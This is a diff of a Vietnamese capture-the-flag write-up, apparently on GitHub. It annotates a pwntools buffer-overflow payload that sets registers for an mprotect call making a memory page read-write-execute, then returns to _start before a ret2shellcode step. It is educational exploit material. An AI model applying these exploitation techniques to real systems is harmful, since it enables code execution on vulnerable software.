@@ -1005,29 +1005,48 @@ Thiết lập thanh ghi và gọi syscall:
 
 <img width="530" height="212" alt="Screenshot 2026-12-26 135345" src="https://github.com/user-attachments/assets/b2894b81-80f2-4a5e-83b8-0c3a7b4fc0cb" />
 
+Payload thiết lập thanh ghi:
+
+Đưa syscall number của protect vào ax
 ```py
-page=0x401000
-
-pos=0x401400
-
 payload=b'a'*0x34
 payload+=p64(0x0a)	# ax
+```
 
+Đổi quyền thành `read-write-execute`
+```py
 payload=payload.ljust(0x7d,b'a')
 payload+=p64(7)      # rdx
+```
 
+Đổi nguyên trang kích thước 0x1000
+```py
 payload=payload.ljust(0xc9,b'a')
 payload+=p64(0x1000)  # rsi
+```
 
+Đưa địa chỉ binary muốn đổi quyền vào
+```py
 payload=payload.ljust(0xed,b'a')
 payload+=p64(page)    # rdi
+```
 
+```py
 payload=payload.ljust(0x100,b'a')
 payload+=p64(pos+0x100)  #saved rbp
 
 payload+=p64(exe.sym['_start']+4)  #saved rip
+# Khi gọi mprotect xong thì ret quay về _start để nhập tiếp 
 
 p.send(payload)
 ```
+
+<img width="721" height="381" alt="image" src="https://github.com/user-attachments/assets/245ebf96-171b-45c4-b190-4327fc906f87" />
+
+Lúc này các tham số `mrotect` đã được thiếp lập xong 
+
+<img width="806" height="262" alt="image" src="https://github.com/user-attachments/assets/644f146d-d022-4df9-976c-bff31b8554bb" />
+
+Sau khi chạy `mprotect`,  
 
 ### 2. Ret2shellcode
